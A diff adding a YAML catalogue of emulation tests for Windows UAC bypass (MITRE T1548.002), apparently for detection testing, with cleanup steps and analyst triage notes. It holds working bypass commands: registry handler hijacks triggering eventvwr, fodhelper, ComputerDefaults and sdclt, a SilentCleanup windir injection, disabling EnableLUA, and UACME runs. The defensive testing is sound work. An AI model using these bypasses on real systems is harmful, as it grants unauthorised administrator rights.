@@ -1,0 +1,1501 @@
+attack_technique: T1548.002
+display_name: 'Abuse Elevation Control Mechanism: Bypass User Account Control'
+tactics:
+  - privilege-escalation
+description: |
+  Adversaries bypass User Account Control (UAC) to run code with administrator rights without a consent prompt. Most bypasses abuse Windows programs that elevate automatically (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset, scheduled tasks such as SilentCleanup) by first planting a command in a per-user registry location those programs read. Others weaken UAC itself by changing its policy values.
+
+  Microsoft fixes individual bypasses over time, so which ones still work depends on the Windows build; a failed bypass here usually means that path is closed on the test host.
+defenses:
+  - Setting UAC to 'Always notify', which stops most auto-elevation bypasses.
+  - Running users as standard users rather than local administrators; UAC bypasses only help members of Administrators.
+  - Monitoring HKCU\Software\Classes hijacks (ms-settings, mscfile, Folder) and UAC policy values.
+tests:
+  - id: 217bd463-b913-4406-9f11-310ffa00e0ad
+    name: UAC bypass through the Event Viewer mscfile hijack (reg.exe)
+    description: Points the current user's .msc file association at a payload and starts eventvwr.msc. Event Viewer
+      auto-elevates and runs the payload without a UAC prompt on vulnerable builds.
+    source:
+      type: art
+      art_guid: 5073adf8-9a50-4bd9-b298-a9bd2ead8af9
+      art_name: Bypass UAC using Event Viewer (cmd)
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\mscfile\shell\open\command
+        value: ''
+    execute:
+      shell: cmd
+      command: |
+        del /q "C:\Users\Public\simtest-uac-marker.txt" >nul 2>&1
+        reg.exe add hkcu\software\classes\mscfile\shell\open\command /ve /d "#{payload_command}" /f || exit /b 1
+        cmd.exe /c eventvwr.msc
+        for /l %%i in (1,1,15) do if not exist "C:\Users\Public\simtest-uac-marker.txt" ping -n 2 127.0.0.1 >nul
+        if not exist "C:\Users\Public\simtest-uac-marker.txt" (echo the payload did not run: this bypass did not work on this build or was blocked 1>&2 & exit /b 1)
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 374a2df2-d911-4933-9907-17eb2a03686a
+    name: UAC bypass through the Event Viewer mscfile hijack (PowerShell)
+    description: Same as the reg.exe version, but the hijack is written with PowerShell registry cmdlets.
+    source:
+      type: art
+      art_guid: a6ce9acf-842a-4af6-8f79-539be7608e2b
+      art_name: Bypass UAC using Event Viewer (PowerShell)
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\mscfile\shell\open\command
+        value: ''
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+        New-Item "HKCU:\software\classes\mscfile\shell\open\command" -Force | Out-Null
+        Set-ItemProperty "HKCU:\software\classes\mscfile\shell\open\command" -Name "(default)" -Value "#{payload_command}" -Force
+        Start-Process "C:\Windows\System32\eventvwr.msc"
+        for ($i = 0; $i -lt 15 -and -not (Test-Path "C:\Users\Public\simtest-uac-marker.txt"); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path "C:\Users\Public\simtest-uac-marker.txt")) { Write-Error "the payload did not run: this bypass did not work on this build (patched?) or was blocked"; exit 1 }
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 886b9749-05aa-4d6d-8d01-fb1287304709
+    name: UAC bypass through the fodhelper ms-settings hijack (reg.exe)
+    description: Hijacks the current user's ms-settings protocol handler (with an empty DelegateExecute) and starts
+      fodhelper.exe, which auto-elevates and runs the payload.
+    source:
+      type: art
+      art_guid: 58f641ea-12e3-499a-b684-44dee46bd182
+      art_name: Bypass UAC using Fodhelper
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\ms-settings\shell\open\command
+        value: ''
+      - key: HKCU\Software\Classes\ms-settings\shell\open\command
+        value: DelegateExecute
+    execute:
+      shell: cmd
+      command: |
+        del /q "C:\Users\Public\simtest-uac-marker.txt" >nul 2>&1
+        reg.exe add hkcu\software\classes\ms-settings\shell\open\command /ve /d "#{payload_command}" /f || exit /b 1
+        reg.exe add hkcu\software\classes\ms-settings\shell\open\command /v "DelegateExecute" /f || exit /b 1
+        start "" fodhelper.exe
+        for /l %%i in (1,1,15) do if not exist "C:\Users\Public\simtest-uac-marker.txt" ping -n 2 127.0.0.1 >nul
+        if not exist "C:\Users\Public\simtest-uac-marker.txt" (echo the payload did not run: this bypass did not work on this build or was blocked 1>&2 & exit /b 1)
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 4807abcc-7528-42f6-b930-db87f2567251
+    name: UAC bypass through the fodhelper ms-settings hijack (PowerShell)
+    description: Same as the reg.exe fodhelper bypass, but the hijack is written with PowerShell registry cmdlets.
+    source:
+      type: art
+      art_guid: 3f627297-6c38-4e7d-a278-fc2563eaaeaa
+      art_name: Bypass UAC using Fodhelper - PowerShell
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\ms-settings\shell\open\command
+        value: ''
+      - key: HKCU\Software\Classes\ms-settings\shell\open\command
+        value: DelegateExecute
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+        New-Item "HKCU:\software\classes\ms-settings\shell\open\command" -Force | Out-Null
+        New-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name "DelegateExecute" -Value "" -Force | Out-Null
+        Set-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name "(default)" -Value "#{payload_command}" -Force
+        Start-Process "C:\Windows\System32\fodhelper.exe"
+        for ($i = 0; $i -lt 15 -and -not (Test-Path "C:\Users\Public\simtest-uac-marker.txt"); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path "C:\Users\Public\simtest-uac-marker.txt")) { Write-Error "the payload did not run: this bypass did not work on this build (patched?) or was blocked"; exit 1 }
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: bcf9f26c-26dc-4c00-84d5-1aa3b9c7ce43
+    name: UAC bypass through the ComputerDefaults ms-settings hijack
+    description: Uses the same ms-settings hijack as fodhelper, triggered by ComputerDefaults.exe, another auto-elevating
+      binary.
+    source:
+      type: art
+      art_guid: 3c51abf2-44bf-42d8-9111-dc96ff66750f
+      art_name: Bypass UAC using ComputerDefaults (PowerShell)
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\ms-settings\shell\open\command
+        value: ''
+      - key: HKCU\Software\Classes\ms-settings\shell\open\command
+        value: DelegateExecute
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+        New-Item "HKCU:\software\classes\ms-settings\shell\open\command" -Force | Out-Null
+        New-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name "DelegateExecute" -Value "" -Force | Out-Null
+        Set-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name "(default)" -Value "#{payload_command}" -Force
+        Start-Process "C:\Windows\System32\ComputerDefaults.exe"
+        for ($i = 0; $i -lt 15 -and -not (Test-Path "C:\Users\Public\simtest-uac-marker.txt"); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path "C:\Users\Public\simtest-uac-marker.txt")) { Write-Error "the payload did not run: this bypass did not work on this build (patched?) or was blocked"; exit 1 }
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 52f0318a-5f27-4c41-9ed4-2749c303a2b7
+    name: Mock trusted directory created for a UAC bypass (C:\Windows \System32)
+    description: Creates a fake "C:\Windows \System32" folder (with a trailing space) holding a copy of cmd.exe named
+      mmc.exe, and a symbolic link to it. Windows' auto-elevation checks can treat the mock folder as trusted. This
+      test sets up the mock folder; it does not trigger elevation.
+    source:
+      type: art
+      art_guid: f7a35090-6f7f-4f64-bb47-d657bf5b10c1
+      art_name: Bypass UAC by Mocking Trusted Directories
+      changes: Success checks the mock folder, the copy and the link exist; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      executable_binary:
+        description: Binary copied as the fake mmc.exe.
+        type: path
+        default: C:\Windows\System32\cmd.exe
+    execute:
+      shell: cmd
+      command: |
+        mkdir "\\?\C:\Windows \System32\" || exit /b 1
+        copy "#{executable_binary}" "\\?\C:\Windows \System32\mmc.exe" || exit /b 1
+        mklink c:\simtest-testbypass.exe "\\?\C:\Windows \System32\mmc.exe" || exit /b 1
+    success_criteria: The mock C:\Windows \System32 folder holds mmc.exe and the link c:\simtest-testbypass.exe points
+      at it.
+    cleanup:
+      shell: cmd
+      command: |
+        rd "\\?\C:\Windows \" /S /Q >nul 2>nul
+        del "c:\simtest-testbypass.exe" >nul 2>nul
+      verify: |
+        if exist "\\?\C:\Windows \System32\mmc.exe" exit /b 1
+        if exist "c:\simtest-testbypass.exe" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Folders named "C:\Windows " (trailing space) or files created under them; any process running from such
+        a path.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 6f8f6682-9b1b-429e-97e9-c64aa7cb5a36
+    name: UAC bypass through the sdclt Folder handler hijack
+    description: Hijacks the current user's Folder open command (with DelegateExecute) and starts sdclt.exe, which
+      auto-elevates and runs the payload. While the hijack is in place, opening folders in Explorer runs the payload,
+      so the runner restores it straight away.
+    source:
+      type: art
+      art_guid: 3be891eb-4608-4173-87e8-78b494c029b7
+      art_name: Bypass UAC using sdclt DelegateExecute
+      changes: The runner records the hijacked registry values and restores exactly what was there (ART deletes the
+        keys); the payload writes a marker file instead of opening an elevated window, so success means the bypass
+        really ran code; a build where the bypass is fixed is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Software\Classes\Folder\shell\open\command
+        value: ''
+      - key: HKCU\Software\Classes\Folder\shell\open\command
+        value: DelegateExecute
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+        New-Item -Force -Path "HKCU:\Software\Classes\Folder\shell\open\command" -Value '#{payload_command}' | Out-Null
+        New-ItemProperty -Force -Path "HKCU:\Software\Classes\Folder\shell\open\command" -Name "DelegateExecute" | Out-Null
+        Start-Process -FilePath $env:windir\system32\sdclt.exe
+        for ($i = 0; $i -lt 15 -and -not (Test-Path "C:\Users\Public\simtest-uac-marker.txt"); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path "C:\Users\Public\simtest-uac-marker.txt")) { Write-Error "the payload did not run: this bypass did not work on this build (patched?) or was blocked"; exit 1 }
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to a shell\open\command key under HKCU\Software\Classes followed by an auto-elevating binary
+        (eventvwr, fodhelper, ComputerDefaults, sdclt, WSReset) starting a child process.
+      false_positives: None expected; users do not override these classes.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: 4155f667-6f04-4a10-8ca0-1831f2cf6014
+    name: UAC turned off entirely (EnableLUA = 0)
+    description: Sets EnableLUA to 0, which turns User Account Control off after the next reboot. The runner restores
+      the exact previous value immediately.
+    source:
+      type: art
+      art_guid: 9e8af564-53ec-407e-aaa8-3cb20c3af7f9
+      art_name: Disable UAC using reg.exe
+      changes: The runner restores the exact previous value (ART sets 1, which may not be what the host had); the
+        exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+        value: EnableLUA
+    execute:
+      shell: cmd
+      command: |
+        reg.exe ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLUA /t REG_DWORD /d 0 /f
+    success_criteria: reg.exe sets EnableLUA to 0 and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Any write of EnableLUA = 0; it is almost never legitimate.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: fe5c3234-1e59-4501-999d-0bdbcf27cb65
+    name: UAC bypass through the SilentCleanup task and the windir variable
+    description: Sets a per-user windir environment value that injects a command, then runs the SilentCleanup scheduled
+      task, which runs elevated and expands %windir%, so the injected command runs elevated.
+    source:
+      type: art
+      art_guid: 28104f8a-4ff1-4582-bcf6-699dce156608
+      art_name: Bypass UAC using SilentCleanup task
+      changes: ART's batch file is inlined without its console resizing; the injected command writes a marker file
+        instead of opening an elevated PowerShell window, so success means the bypass ran; the runner records and
+        restores the windir value; a fixed build is reported as a failure.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command the bypass runs elevated. The default writes a marker file so success can be checked.
+        type: string
+        default: C:\Windows\System32\cmd.exe /c echo SimTest> C:\Users\Public\simtest-uac-marker.txt
+    registry:
+      - key: HKCU\Environment
+        value: windir
+    execute:
+      shell: cmd
+      command: |
+        del /q "C:\Users\Public\simtest-uac-marker.txt" >nul 2>&1
+        reg add "HKCU\Environment" /v "windir" /d "#{payload_command}&REM " /f >nul || exit /b 1
+        ping -n 3 127.0.0.1 >nul
+        schtasks /run /tn \Microsoft\Windows\DiskCleanup\SilentCleanup /I >nul
+        for /l %%i in (1,1,15) do if not exist "C:\Users\Public\simtest-uac-marker.txt" ping -n 2 127.0.0.1 >nul
+        if not exist "C:\Users\Public\simtest-uac-marker.txt" (echo the payload did not run: this bypass did not work on this build or was blocked 1>&2 & exit /b 1)
+        reg delete "HKCU\Environment" /v "windir" /F >nul 2>&1
+    success_criteria: 'The bypass runs the payload elevated: the marker file appears within 15 seconds. On builds
+      where this bypass is fixed, the test fails, which shows the path is closed.'
+    cleanup:
+      shell: powershell
+      command: Remove-Item "C:\Users\Public\simtest-uac-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "C:\Users\Public\simtest-uac-marker.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: A windir (or systemroot) value under HKCU\Environment, followed by the SilentCleanup task starting a
+        child process.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+
+  - id: f19273a0-62b6-41b7-8c47-22e110af47a3
+    name: UAC bypass with UACME (Akagi) method 23
+    description: Runs UACME's Akagi build for method 23, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: 8ceab7a2-563a-47d2-b5ba-0995211128d7
+      art_name: UACME Bypass Method 23
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "23 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 23 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 23 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 23 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 4f4708b2-4d8b-4966-8c67-ad714be8e807
+    name: UAC bypass with UACME (Akagi) method 31
+    description: Runs UACME's Akagi build for method 31, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: b0f76240-9f33-4d34-90e8-3a7d501beb15
+      art_name: UACME Bypass Method 31
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "31 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 31 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 31 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 31 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Unsigned executables followed by auto-elevating Windows binaries starting cmd.exe or other shells at
+        high integrity.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1548.002/T1548.002.yaml
+      - https://github.com/hfiref0x/UACME
+
+  - id: 9f2f7110-fda6-4847-8687-7dc5e43b4e3b
+    name: UAC bypass with UACME (Akagi) method 33
+    description: Runs UACME's Akagi build for method 33, which uses one of the documented UAC bypass techniques to
+      start its default payload (an elevated cmd.exe). UACME methods change registry values or files during the bypass
+      and normally undo them; SimTest cannot check every method's own clean-up, so run only on lab hosts.
+    source:
+      type: art
+      art_guid: e514bb03-f71c-4b22-9092-9f961ec6fb03
+      art_name: UACME Bypass Method 33
+      changes: UACME comes from the hash-pinned manifest; ART's cleanup kills every cmd.exe and mmc.exe on the machine,
+        including the user's own and the runner's; this version only closes processes started after the test began;
+        success checks the method started a new process.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: uacme
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-uac-procs.txt"
+        $dir = Split-Path -Parent "#{tool:uacme}"
+        $exe = Join-Path $dir "33 Akagi64.exe"
+        if (-not (Test-Path $exe)) { Write-Error "the method 33 build is not in the UACME bundle"; exit 1 }
+        Start-Process -FilePath $exe
+        Start-Sleep -Seconds 10
+        $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+        $new = Get-Process cmd, mmc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+        if (-not $new) { Write-Error "method 33 started no payload: it may be fixed on this build or blocked"; exit 1 }
+    success_criteria: Akagi method 33 starts its payload (a new cmd.exe or mmc.exe appears).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            Get-Process cmd, mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" -and $_.Id -ne $PID } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-uac-procs.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-uac-procs.txt")
+            $left = Get-Process mmc, calc, CalculatorApp -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }
+            if ($left) { exit 1 }
+            Remove-Item "$env:TEMP\simtest-uac-procs.txt" -Force
+        }
+        exit 0
